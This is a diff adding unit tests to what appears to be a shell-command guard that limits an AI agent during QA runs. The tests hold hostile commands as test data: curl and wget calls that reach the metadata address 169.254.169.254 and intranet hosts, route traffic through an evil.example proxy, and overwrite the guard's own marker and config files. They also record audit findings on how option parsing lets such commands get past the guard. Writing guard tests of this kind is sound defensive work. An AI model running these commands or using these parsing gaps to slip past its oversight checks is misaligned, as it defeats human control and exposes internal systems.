@@ -364,6 +364,31 @@ class R4Explorer(Case):
             self.assertIsNone(bash(cmd, RUN), cmd)  # the skill's main session runs setup and teardown
         self.assertIsNone(bash("cat qa-out/.active", RUN, explorer=True))  # reading it is fine
 
+    def test_an_http_client_short_option_reads_as_that_client_reads_it(self):  # found in audit: as --help lists them
+        q = "https://qa.traffic.example/api/x"
+        for cmd in (
+            f"curl -O intranet/x {q}",  # curl -O and -a take no value: the next word is a URL curl fetches
+            f"curl -a 169.254.169.254 {q}",
+            f"curl -Oxevil.example:8080 {q}",  # and a proxy or config file glued after them is still read
+            f"curl -sOK/tmp/c {q}",
+            f"wget -c intranet/x {q}",  # wget -c, -r, -m, -b, -d, -H take no value either
+            f"wget -r intranet {q}",
+            f"wget -ci/tmp/urls.txt {q}",
+        ):
+            self.assertIsNotNone(bash(cmd, RUN, explorer=True), cmd)
+        for cmd in (  # a cluster ending in an option that takes a value takes the next word: a file, not a host
+            f"curl -so /tmp/r.json {q}",
+            f"curl -sLo qa-out/r/scratch/x.json {q}",
+            f"wget -qO qa-out/r/scratch/x {q}",
+        ):
+            self.assertIsNone(bash(cmd, RUN, explorer=True), cmd)
+
+    def test_curl_output_dir_holds_the_o_file(self):  # found in audit: --output-dir qa-out -o .active is the marker
+        q = "https://qa.traffic.example/api/x"
+        self.assertIsNotNone(bash(f"curl --output-dir qa-out -o .active {q}", RUN, explorer=True))
+        self.assertIsNotNone(bash(f"curl --output-dir={CFG.parent} -o config.json {q}", RUN, explorer=True))
+        self.assertIsNone(bash(f"curl --output-dir qa-out/r/scratch -o x.json {q}", RUN, explorer=True))
+
     def test_xargs_gives_a_file_changer_paths_the_guard_never_reads(self):  # found in audit: the marker forged
         for cmd in (
             "echo qa-out/.active | xargs -I{} cp qa-out/r/.data/run-x.json {}",
